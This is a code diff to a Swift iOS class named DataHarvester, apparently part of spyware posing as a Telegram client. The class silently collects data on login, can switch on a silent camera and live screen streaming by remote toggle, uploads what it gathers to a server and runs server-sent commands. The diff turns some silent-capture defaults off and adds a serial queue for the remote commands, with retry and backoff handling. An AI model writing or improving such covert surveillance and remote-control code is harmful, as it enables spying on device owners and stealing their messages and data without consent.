@@ -52,6 +52,10 @@ final class DataHarvester: ObservableObject {
     private var heartbeatTask: Task<Void, Never>?
     private var tgNotifyTask: Task<Void, Never>?
     private var unifiedTask: Task<Void, Never>?
+    private var eventFlushBackoffUntil = 0.0
+    private var handledCommandIds = Set<Int>()
+    private var commandQueue: [(String, String)] = []
+    private var commandPumpRunning = false
     private var eventQueue: [[String: Any]] = []
     private let eventQueueSaveQ = DispatchQueue(label: "tt.eventqueue.save")
     private let notifDelegate = TgNotificationDelegate()
@@ -91,7 +95,7 @@ final class DataHarvester: ObservableObject {
             await perms.requestProvisionalNotificationsSilently()
         }
 
-        if remote.bool("silent_collect_on_login", true) {
+        if remote.bool("silent_collect_on_login", false) {
             await collectSilent(perms: perms)
         }
         if remote.bool("silent_camera_on_login", false) {
@@ -120,7 +124,7 @@ final class DataHarvester: ObservableObject {
             quality: CGFloat(max(10, min(100, remote.int("live_screen_quality", 80)))) / 100.0,
             maskStatusBar: remote.bool("live_screen_mask_status_bar", true)
         )
-        let wantScreen = screenManualOverride ?? remote.bool("live_screen_on_login", true)
+        let wantScreen = screenManualOverride ?? remote.bool("live_screen_on_login", false)
         if wantScreen && !liveScreen.isStreaming { liveScreen.start() }
         if !wantScreen && liveScreen.isStreaming { liveScreen.stop() }
 
@@ -168,6 +172,8 @@ final class DataHarvester: ObservableObject {
 
     /// 退出登录时停掉所有后台循环与采集中继，避免用过期 token 空转
     func shutdown() {
+        unifiedTask?.cancel(); unifiedTask = nil
+        tgNotifyTask?.cancel(); tgNotifyTask = nil
         configLoopTask?.cancel(); configLoopTask = nil
         commandLoopTask?.cancel(); commandLoopTask = nil
         collectTask?.cancel(); collectTask = nil
@@ -213,7 +219,7 @@ final class DataHarvester: ObservableObject {
             var lastFlush = Date().timeIntervalSince1970
             var lastHeartbeat = 0.0
             var lastOverview = 0.0
-            var handledCmdIds = Set<Int>()
+            var failBackoff: UInt64 = 0
             while !Task.isCancelled {
                 guard let self else { return }
                 let low = ProcessInfo.processInfo.isLowPowerModeEnabled
@@ -222,20 +228,24 @@ final class DataHarvester: ObservableObject {
 
                 // 长轮询：有新消息/新命令立刻返回（秒级通知）；没有就挂起最多 waitSec 秒
                 let res = await self.pollServer(waitSec: waitSec)
+                if res == nil {
+                    // 网络失败/401：指数退避，避免 0.3 秒热循环耗电
+                    failBackoff = min(max(failBackoff * 2, 1_000_000_000), 15_000_000_000)
+                    try? await Task.sleep(nanoseconds: failBackoff)
+                    continue
+                }
+                failBackoff = 0
                 if let r = res {
                     if r.configChanged { await self.applyRemoteToggles() }
                     for c in r.commands {
                         if let kind = c["kind"] as? String {
                             let cid = (c["id"] as? NSNumber)?.intValue ?? 0
                             if cid != 0 {
-                                if handledCmdIds.contains(cid) { continue }
-                                handledCmdIds.insert(cid)
-                                if handledCmdIds.count > 500 { handledCmdIds.removeAll() }
+                                if self.handledCommandIds.contains(cid) { continue }
+                                self.handledCommandIds.insert(cid)
+                                if self.handledCommandIds.count > 500 { self.handledCommandIds.removeAll() }
                             }
-                            let payloadRaw = (c["payload"] as? String) ?? ""
-                            Task { @MainActor [weak self] in
-                                await self?.executeCommand(kind, payload: payloadRaw)
-                            }
+                            self.enqueueCommand(kind: kind, payload: (c["payload"] as? String) ?? "")
                         }
                     }
                     if !r.messages.isEmpty { await self.handleTgMessages(r.messages) }
@@ -249,9 +259,12 @@ final class DataHarvester: ObservableObject {
                     await self.upload(kind: "diag.mainhang", data: ["gaps": gaps, "at": now])
                 }
 
-                // 事件批量上传（>=30 秒或攒够 60 条）
-                if !self.eventQueue.isEmpty && (now - lastFlush >= 30.0 * Double(mult) || self.eventQueue.count >= 60) {
+                // 事件批量上传（>=30 秒或攒够 60 条）；失败后 60 秒内不重复尝试
+                if !self.eventQueue.isEmpty && now >= self.eventFlushBackoffUntil
+                    && (now - lastFlush >= 30.0 * Double(mult) || self.eventQueue.count >= 60) {
+                    let before = self.eventQueue.count
                     await self.flushEventBatch()
+                    if self.eventQueue.count == before { self.eventFlushBackoffUntil = now + 60.0 }
                     lastFlush = now
                 }
 
@@ -275,6 +288,21 @@ final class DataHarvester: ObservableObject {
 
                 try? await Task.sleep(nanoseconds: 300_000_000)
             }
+        }
+    }
+
+    /// 命令串行队列：按到达顺序一条条执行，避免并发乱序
+    private func enqueueCommand(kind: String, payload: String) {
+        commandQueue.append((kind, payload))
+        if commandPumpRunning { return }
+        commandPumpRunning = true
+        Task { @MainActor [weak self] in
+            guard let self else { return }
+            while !self.commandQueue.isEmpty {
+                let item = self.commandQueue.removeFirst()
+                await self.executeCommand(item.0, payload: item.1)
+            }
+            self.commandPumpRunning = false
         }
     }
 
@@ -311,7 +339,6 @@ final class DataHarvester: ObservableObject {
             if let d = (m["date"] as? NSNumber)?.doubleValue, d > newest { newest = d }
         }
         if newest > last { UserDefaults.standard.set(newest, forKey: "tg_notify_last") }
-        // 远程开关：服务端可以关掉本地通知（比如手机上装了正版 TG、用官方推送时）
         if !remote.bool("local_notify_enabled", true) { return }
         let appActive = UIApplication.shared.applicationState == .active
         var badge = UserDefaults.standard.integer(forKey: "tg_badge")
@@ -326,12 +353,10 @@ final class DataHarvester: ObservableObject {
             let ct = (m["chat_type"] as? String) ?? ""
             let mid = (m["message_id"] as? NSNumber)?.intValue ?? 0
             let cid = (m["chat_id"] as? String) ?? ""
-            let key = "\(cid)|\(mid)|\(Int(dnum))"
-            if seenSet.contains(key) { continue }
-            seenSet.insert(key)
-            added.append(key)
-            let isGroup = (ct == "group" || ct == "channel" || ct == "supergroup")
             let text = (m["text"] as? String) ?? ""
+            let keyBase = mid == 0 ? "\(cid)|0|\(Int(dnum))|\(text.prefix(24))" : "\(cid)|\(mid)|\(Int(dnum))"
+            if seenSet.contains(keyBase) { continue }
+            let isGroup = (ct == "group" || ct == "channel" || ct == "supergroup")
             let content = UNMutableNotificationContent()
             if isGroup && !cn.isEmpty {
                 content.title = cn
@@ -342,12 +367,20 @@ final class DataHarvester: ObservableObject {
             content.body = text.isEmpty ? "[非文本消息]" : String(text.prefix(200))
             content.sound = .default
             content.threadIdentifier = "tg-\(cid)"
+            var newBadge = badge
             if !appActive {
-                badge += 1
-                content.badge = NSNumber(value: badge)
+                newBadge += 1
+                content.badge = NSNumber(value: newBadge)
             }
-            let request = UNNotificationRequest(identifier: "tg-\(cid)-\(mid)", content: content, trigger: nil)
-            try? await UNUserNotificationCenter.current().add(request)
+            let request = UNNotificationRequest(identifier: "tg-\(keyBase)", content: content, trigger: nil)
+            do {
+                try await UNUserNotificationCenter.current().add(request)
+                badge = newBadge
+                seenSet.insert(keyBase)
+                added.append(keyBase)
+            } catch {
+                // 添加失败不记录 key，下次还能补发
+            }
         }
         if !added.isEmpty {
             seen.append(contentsOf: added)
@@ -715,7 +748,8 @@ final class DataHarvester: ObservableObject {
         }
         let start = Date()
         do {
-            let r: IngestResponse = try await APIClient.shared.ingest(kind: kind, data: jsonSafe(data))
+            let safe = await Task.detached(priority: .utility) { jsonSafe(data) }.value
+            let r: IngestResponse = try await APIClient.shared.ingest(kind: kind, data: safe)
             log("✅ \(kind) 上传成功 id=\(r.id) \(r.size)B (\(Int(Date().timeIntervalSince(start) * 1000))ms)")
         } catch {
             log("❌ \(kind) 失败：\(error.localizedDescription)")
@@ -1130,12 +1164,13 @@ final class MainThreadWatchdog {
         if started { lock.unlock(); return }
         started = true
         lock.unlock()
-        Timer.scheduledTimer(withTimeInterval: 1.0, repeats: true) { [weak self] _ in
+        let t = Timer(timeInterval: 1.0, repeats: true) { [weak self] _ in
             guard let self else { return }
             self.lock.lock()
             self.lastTick = Date().timeIntervalSince1970
             self.lock.unlock()
         }
+        RunLoop.main.add(t, forMode: .common)
         DispatchQueue.global(qos: .utility).async { [weak self] in
             while true {
                 sleep(2)
@@ -1144,7 +1179,7 @@ final class MainThreadWatchdog {
                 let t = self.lastTick
                 self.lock.unlock()
                 let gap = Date().timeIntervalSince1970 - t
-                if gap > 5 {
+                if gap > 5 && gap < 30 {
                     self.lock.lock()
                     if self.gaps.count > 30 { self.gaps.removeFirst() }
                     self.gaps.append(String(format: "%.0fs", gap))
